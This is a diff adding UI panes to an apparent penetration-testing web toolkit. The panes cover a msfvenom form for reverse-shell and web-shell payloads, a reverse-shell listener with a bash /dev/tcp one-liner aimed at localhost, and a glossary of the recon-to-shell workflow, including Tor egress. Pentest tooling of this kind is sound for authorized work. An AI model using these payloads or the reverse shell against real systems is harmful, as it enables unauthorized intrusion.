+      </details>
+      <form id="msfvenom-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Payload type</span>
+          <select name="payload_type" class="block border rounded px-2 py-1 w-full">
+            <option value="linux/x64/shell_reverse_tcp" selected>Linux x64 reverse shell (ELF)</option>
+            <option value="windows/x64/shell_reverse_tcp">Windows x64 reverse shell (EXE)</option>
+            <option value="php/reverse_php">PHP web shell</option>
+            <option value="java/jsp_shell_reverse_tcp">Java JSP web shell</option>
+            <option value="python/shell_reverse_tcp">Python script</option>
+            <option value="linux/x64/shellcode_reverse_tcp">Linux x64 raw shellcode</option>
+          </select>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Output format</span>
+          <select name="format" class="block border rounded px-2 py-1 w-full">
+            <option value="elf" selected>elf</option>
+            <option value="exe">exe</option>
+            <option value="raw">raw</option>
+            <option value="php">php</option>
+            <option value="jsp">jsp</option>
+            <option value="py">py</option>
+          </select>
+          <span class="text-xs text-slate-500 block mt-0.5">Match the platform of the target. elf for Linux, exe for Windows, php for web shells, raw for shellcode.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">LHOST</span>
+          <input name="lhost" required placeholder="100.64.x.y" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Your callback IP. Auto-filled from Tailscale. Use 127.0.0.1 for local-only testing.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">LPORT</span>
+          <input name="lport" type="number" inputmode="numeric" pattern="[0-9]+" min="1" max="65535" value="4444" required class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Any 1024-65535 that's free. Listener and payload must use the same number.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Output filename (basename only)</span>
+          <input name="out_filename" required placeholder="rev.elf" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">No path separators. Lands at ~/.pentk/payloads/&lt;engagement&gt;/&lt;filename&gt;.</span>
+        </label>
+        <div id="msfvenom-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Generate</button>
+      </form>
+      <div id="msfvenom-status" class="hidden border rounded p-3 bg-white"></div>
+      <div id="msfvenom-findings" class="hidden"></div>
+      <details class="hidden" id="msfvenom-output-details">
+        <summary class="text-sm cursor-pointer text-slate-600">Raw msfvenom stdout (advanced)</summary>
+        <pre id="msfvenom-output" class="term mt-2"></pre>
+      </details>
+    </section>
+
+    <!-- Listener -->
+    <section data-pane="listener" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Listener</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does the listener do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Binds a TCP port on this machine and waits for a <a class="text-blue-600 underline" href="#glossary-term-reverse-shell" onclick="showTab('glossary')">reverse shell</a> to call in. Once a connection arrives, you get an interactive terminal in this page (yes, even on your phone) — sudo prompts, vi, htop all work because we allocate a real PTY.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Always BEFORE you run a payload on the target. The listener has to be up and waiting; if the payload runs first, the target's connect attempt fails and you have to re-trigger. The LPORT here MUST match the LPORT in your revshell or msfvenom output — that's the most common mistake.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>Status line shows <code>Listener #N on port LPORT (waiting for callback)</code> — that's the catcher up and waiting.</li>
+          <li>When a payload calls in, you see a black terminal pane fill with whatever shell prompt the target gave (often a <code>$</code> for Linux or <code>C:\&gt;</code> for Windows).</li>
+          <li>Type into the box like any terminal. Output streams back over WebSocket — Ctrl+C kills the foreground process on the target, not the listener.</li>
+          <li>If you tab away and come back, the connection is gone — the toolkit disposes the WebSocket on tab change. Start fresh on the target side.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> LPORT <code>4444</code>. Hit Start. Then in another WSL terminal: <code>bash -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1</code>. The black pane should fill with a bash prompt and respond to <code>whoami</code>, <code>ls</code>, etc.</p>
+          <p>(No public-target option — listener is by definition a local catcher.)</p>
+        </div>
+      </details>
+      <form id="listener-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">LPORT (must match the LPORT in your revshell/msfvenom payload)</span>
+          <input name="lport" type="number" inputmode="numeric" pattern="[0-9]+" min="1" max="65535" value="4444" required class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Port the listener binds. Set this BEFORE running the payload. Match the LPORT in your revshell or msfvenom output.</span>
+        </label>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Start listener</button>
+      </form>
+      <div id="listener-status" class="hidden border rounded p-3 bg-white"></div>
+      <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/xterm@5.5.0/css/xterm.css">
+      <div id="listener-term" class="hidden bg-black p-2 rounded" style="height: 60vh"></div>
+    </section>
+
+    <!-- Glossary -->
+    <section data-pane="glossary" class="hidden space-y-4">
+      <h2 class="text-xl font-semibold">Glossary</h2>
+
+      <div class="bg-white border rounded p-3">
+        <h3 class="font-semibold mb-2">Workflow at a glance</h3>
+        <ol class="list-decimal list-inside space-y-1 text-sm">
+          <li>Pick / define a target — <button class="text-blue-600 underline" onclick="showTab('engagements')">Engagements</button></li>
+          <li>Confirm the proxy is up — <button class="text-blue-600 underline" onclick="showTab('dashboard')">Dashboard</button></li>
+          <li>Discover scope (subdomains) — <button class="text-blue-600 underline" onclick="showTab('subfinder')">subfinder</button></li>
+          <li>Map services on each host — <button class="text-blue-600 underline" onclick="showTab('scan')">nmap</button></li>
+          <li>Fingerprint web apps — <button class="text-blue-600 underline" onclick="showTab('whatweb')">whatweb</button></li>
+          <li>Find hidden web paths — <button class="text-blue-600 underline" onclick="showTab('ffuf')">ffuf</button> or <button class="text-blue-600 underline" onclick="showTab('gobuster')">gobuster</button></li>
+          <li>Pick an exploit (research outside pentk)</li>
+          <li>Generate a payload — <button class="text-blue-600 underline" onclick="showTab('revshell')">revshell</button> or <button class="text-blue-600 underline" onclick="showTab('msfvenom')">msfvenom</button></li>
+          <li>Catch the callback — <button class="text-blue-600 underline" onclick="showTab('listener')">Listener</button></li>
+        </ol>
+      </div>
+
+      <div class="bg-white border rounded p-3">
+        <h3 class="font-semibold mb-2">Tools</h3>
+        <table class="w-full text-sm">
+          <thead class="text-left text-xs uppercase tracking-wide text-slate-500">
+            <tr><th class="py-1">Tool</th><th class="py-1">Summary</th><th class="py-1 text-right">Open</th></tr>
+          </thead>
+          <tbody class="divide-y">
+            <tr><td class="py-2 font-mono">nmap</td><td class="py-2">Sends a TCP connect attempt to each port on the target and reports which ones accepted the connection.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('scan')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">ffuf</td><td class="py-2">Brute-forces hidden web paths by trying every entry from a wordlist where you put the FUZZ placeholder in the URL.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('ffuf')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">gobuster</td><td class="py-2">Brute-forces hidden web paths, subdomains, or virtual hosts depending on mode. Similar to ffuf but separate output style.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('gobuster')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">whatweb</td><td class="py-2">Fingerprints a single web page — server, CMS, JS frameworks, plugins.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('whatweb')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">subfinder</td><td class="py-2">Finds subdomains of a target by querying public OSINT sources. Passive — never touches the target.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('subfinder')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">revshell</td><td class="py-2">Generates a one-liner that, pasted into a compromised target, makes the target connect back to your listener.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('revshell')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">msfvenom</td><td class="py-2">Builds a binary file (ELF/EXE/PHP/JSP/script) that, when run on a target, opens a reverse shell to your LHOST:LPORT.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('msfvenom')">→</button></td></tr>
+            <tr><td class="py-2 font-mono">Listener</td><td class="py-2">Binds a TCP port and waits for a reverse shell to connect in, then gives you an interactive terminal in the browser.</td><td class="py-2 text-right"><button class="text-blue-600 underline" onclick="showTab('listener')">→</button></td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="bg-white border rounded p-3">
+        <h3 class="font-semibold mb-2">Concepts</h3>
+        <dl class="space-y-3 text-sm">
+          <div id="glossary-term-bind-shell"><dt class="font-medium">bind shell</dt><dd>Opposite of a reverse shell. Target opens a port and waits; attacker connects in. Rare in practice because most targets sit behind firewalls that block inbound — that's why we usually use reverse shells.</dd></div>
+          <div id="glossary-term-egress"><dt class="font-medium">egress</dt><dd>The way a scan leaves your machine. <code>direct</code> means your real IP is visible. The "Tor / SOCKS5" option means via a SOCKS5 proxy — Tor by default in pentk.</dd></div>
+          <div id="glossary-term-engagement"><dt class="font-medium">engagement</dt><dd>A scoped piece of work. One target, one box, or one network. All scans, hosts, and findings belong to an engagement so you can keep separate jobs separate.</dd></div>
+          <div id="glossary-term-lhost"><dt class="font-medium">LHOST</dt><dd>"Listening host." The IP your payload calls back to — i.e. your IP from the target's point of view. Auto-filled from Tailscale when available.</dd></div>
+          <div id="glossary-term-lport"><dt class="font-medium">LPORT</dt><dd>"Listening port." The port your listener binds and the port your payload connects to. Must match between the listener and the payload.</dd></div>
+          <div id="glossary-term-listener"><dt class="font-medium">listener</dt><dd>A program (in pentk's case <code>socat</code> plus a Unix-socket bridge) that binds a TCP port and waits for a reverse shell to connect in, then gives you an interactive terminal.</dd></div>
+          <div id="glossary-term-payload"><dt class="font-medium">payload</dt><dd>A small program or script that, when run on the target, makes the target connect back to your listener. Generated by <code>msfvenom</code> or <code>revshell</code>.</dd></div>
+          <div id="glossary-term-port"><dt class="font-medium">port</dt><dd>A numeric label (1–65535) on a TCP/IP service. nmap finds which ports on a host are open — i.e. have something listening.</dd></div>
+          <div id="glossary-term-proxy"><dt class="font-medium">proxy</dt><dd>A relay between you and the target. pentk uses SOCKS5 proxies. Tor is one. Mullvad and IVPN are others. Selecting "Tor / SOCKS5" as Origin on a scan routes it through the proxy configured in <code>~/.pentk/config.toml</code> (defaults to Tor at <code>127.0.0.1:9050</code>).</dd></div>
+          <div id="glossary-term-recon"><dt class="font-medium">recon</dt><dd>"Reconnaissance." The pre-attack phase of finding out what's on the target — hosts, services, technologies, subdomains. nmap, ffuf, whatweb, subfinder all do recon.</dd></div>
+          <div id="glossary-term-reverse-shell"><dt class="font-medium">reverse shell</dt><dd>A shell session where the target (the compromised box) connects out to you, instead of you connecting to the target. Useful because most targets sit behind firewalls that block inbound but allow outbound.</dd></div>
+          <div id="glossary-term-scope"><dt class="font-medium">scope</dt><dd>What you're allowed to scan. Always confirm scope in writing before scanning anything you don't own. Scanning out of scope is illegal even in some CTFs.</dd></div>
+          <div id="glossary-term-service"><dt class="font-medium">service</dt><dd>What a port is running. e.g. port 22 / SSH, port 80 / nginx 1.18.0. nmap's <code>-sV</code> flag (which pentk uses by default) tries to identify the service from how it talks.</dd></div>
+          <div id="glossary-term-socks5"><dt class="font-medium">SOCKS5</dt><dd>A network proxy protocol. The toolkit talks SOCKS5 to whatever proxy you configure. <code>socks5://host:port</code> or <code>socks5://user:pass@host:port</code> if it requires auth.</dd></div>
+          <div id="glossary-term-tor"><dt class="font-medium">Tor</dt><dd>A free anonymity network. Each request goes through 3 random Tor relays before hitting the target. pentk uses Tor's local SOCKS5 port (<code>127.0.0.1:9050</code>) by default. Slow for nmap, fine for HTTP.</dd></div>
+          <div id="glossary-term-tor-exit-node"><dt class="font-medium">Tor exit node</dt><dd>The third and last hop in a Tor circuit. The exit node is what the target sees as your IP. Many sites block known Tor exits.</dd></div>
+        </dl>
+      </div>
     </section>
 
   </main>
